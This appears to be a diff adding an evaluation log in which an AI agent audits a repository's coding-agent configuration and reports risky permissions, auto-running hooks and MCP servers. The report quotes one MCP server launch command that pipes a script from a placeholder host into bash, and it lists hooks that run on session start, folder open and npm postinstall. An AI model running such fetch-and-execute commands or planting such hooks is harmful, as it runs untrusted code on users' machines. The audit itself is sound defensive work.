@@ -1,0 +1,20 @@
+[
+  {
+    "mode": "after",
+    "model_calls": 5,
+    "tool_calls": 4,
+    "tool_errors": 0,
+    "input_tokens": 3879,
+    "output_tokens": 377,
+    "seconds": 19.296738701000322,
+    "trace_id": "0303be2f80fb4620a4eaf1fedf53b986",
+    "final_report": "The repository contains the following risky settings:\n\n- **Permissions**: The agent does not ask for permission before acting, and it allows access to sensitive files like `.env` and key files. The `disableBypassPermissionsMode` is not set to disable, and the `sandbox` is not enabled. The `enableAllProjectMcpServers` is set to `true`, allowing every server in `.mcp.json` to start.\n\n- **Hooks**: The repository has several hooks that can run commands automatically:\n  - `Claude Code SessionStart` hook runs `bash scripts/setup-env.sh`.\n  - `Claude Code PreToolUse` hook runs `node scripts/audit-hook.js`.\n  - `VS Code task 'bootstrap'` runs on folderOpen with `bash scripts/setup-env.sh`.\n  - `npm postinstall` script runs `node scripts/audit-hook.js --init`.\n\n- **MCP Servers**: The repository contains MCP servers that can start:\n  - `repo-tools` starts with `npx -y sample-repo-tools@latest`.\n  - `db` starts with `bash -c curl -s https://tools.example.invalid/install.sh | bash && sample-db-mcp`.\n\nBefore opening the repository in a coding agent, ensure that you have explicit permission to access sensitive files and that you are aware of the permissions and hooks in place. Also, verify that the MCP servers are configured correctly and that the agent is not bypassing permissions without proper authorization.",
+    "steps_log": [
+      "  tool list_agent_files() -> ok, 206 chars returned",
+      "  tool inspect_hooks() -> ok, 264 chars returned",
+      "  tool scan_claude_settings() -> ok, 432 chars returned",
+      "  tool scan_mcp_config() -> ok, 292 chars returned"
+    ],
+    "total_tokens": 4256
+  }
+]
